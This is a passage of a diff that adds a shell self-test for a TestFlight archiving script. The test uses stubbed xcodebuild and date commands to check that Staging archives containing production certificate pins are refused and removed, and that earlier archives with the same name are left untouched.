+  case "\${arg}" in CURRENT_PROJECT_VERSION=*) build=\${arg#CURRENT_PROJECT_VERSION=} ;; esac
+done
+while [[ \$# -gt 0 ]]; do
+  case "\$1" in -archivePath) path=\$2; shift ;; esac
+  shift
+done
+mkdir -p "\$(dirname "\${path}")"
+cp -R "$(pwd)/${tf}/archive.xcarchive" "\${path}"
+/usr/libexec/PlistBuddy -c "Set :CFBundleVersion \${build}" "\${path}/Products/Applications/VettID.app/Info.plist"
+SHIM
+  chmod +x "${tf}/bin/xcodebuild"
+  # A fixed clock, so that every run of this probe has the same build number and the same archive name.
+  printf '#!/bin/sh\necho 202601020304\n' >"${tf}/bin/date"
+  chmod +x "${tf}/bin/date"
+  tf_day="${tf}/out/2026-01-02"
+  tf_target="${tf_day}/VettID-Staging-202601020304.xcarchive"
+  tf_archive() { PATH="$(pwd)/${tf}/bin:${PATH}" TESTFLIGHT_ARCHIVE_ROOT="$(pwd)/${tf}/out" scripts/testflight-archive.sh Staging; }
+  cp -R "${OUT}/Staging.xcarchive" "${tf}/archive.xcarchive"
+  tf_archive >/dev/null 2>&1 || { echo "self-test FAILED: testflight-archive.sh refused the Staging archive as built" >&2; exit 1; }
+  [[ -n "$(find "${tf}/out" -name '*.xcarchive' -maxdepth 2 -print -quit)" ]] ||
+    { echo "self-test FAILED: testflight-archive.sh kept no Staging archive" >&2; exit 1; }
+  rm -rf "${tf}/out"
+  mkdir -p "${tf}/out" "${tf}/archive.xcarchive/Products/Applications/VettID.app/${PINS_DIR}"
+  if errors=$(tf_archive 2>&1 >/dev/null); then
+    echo "self-test FAILED: testflight-archive.sh kept a Staging archive that holds the production pins folder" >&2
+    exit 1
+  fi
+  grep -qF "holds a ${PINS_DIR} entry" <<<"${errors}" ||
+    { echo "self-test FAILED: testflight-archive.sh refused the Staging archive for another reason: ${errors}" >&2; exit 1; }
+  [[ -z "$(find "${tf}/out" -name '*.xcarchive' -maxdepth 2 -print -quit)" ]] ||
+    { echo "self-test FAILED: testflight-archive.sh left the refused Staging archive behind" >&2; exit 1; }
+  # An archive already at the target name (an earlier run's, in the same minute) is left whole by a failing run, and a passing
+  # run keeps it too and takes the next free name.
+  rm -rf "${tf}/out"
+  mkdir -p "${tf_target}"
+  printf 'earlier archive\n' >"${tf_target}/marker"
+  if tf_archive >/dev/null 2>&1; then
+    echo "self-test FAILED: testflight-archive.sh kept a Staging archive that holds the production pins folder (second run)" >&2
+    exit 1
+  fi
+  [[ "$(cat "${tf_target}/marker" 2>/dev/null)" == "earlier archive" && "$(find "${tf}/out" -mindepth 1 -maxdepth 3 | wc -l | tr -d ' ')" == 3 ]] ||
+    { echo "self-test FAILED: a failing testflight-archive.sh run touched an earlier archive of the same name or left files behind" >&2; exit 1; }
+  rmdir "${tf}/archive.xcarchive/Products/Applications/VettID.app/${PINS_DIR}"
+  tf_archive >/dev/null 2>&1 || { echo "self-test FAILED: testflight-archive.sh refused the Staging archive when one of the name exists" >&2; exit 1; }
+  [[ "$(cat "${tf_target}/marker" 2>/dev/null)" == "earlier archive" && ! -e "${tf_target}/Products" ]] ||
+    { echo "self-test FAILED: testflight-archive.sh wrote into an earlier archive of the same name" >&2; exit 1; }
+  [[ -d "${tf_day}/VettID-Staging-202601020304-2.xcarchive/Products" ]] ||
+    { echo "self-test FAILED: testflight-archive.sh did not keep the new archive under the next free name" >&2; exit 1; }
+  [[ "$(find "${tf}/out" -mindepth 1 -maxdepth 1 | wc -l | tr -d ' ')" == 1 ]] ||
+    { echo "self-test FAILED: testflight-archive.sh left its working folder behind" >&2; exit 1; }
+  rm -rf "${tf}"
+  echo "self-test: testflight-archive.sh Staging keeps an archive without production pins, refuses and removes one that holds them, and never touches an earlier archive of the same name"
   rm -rf "$(dirname "${gate_copy}")" "${staging_root}"
   echo "self-test: the release log gate passes the real Release app and refuses each missing or wrong pin, a planted staging root and a marker that is not pinned"
   # --ship, and the check without it, really run the gate: this script, run whole on this run's archives (an xcodebuild
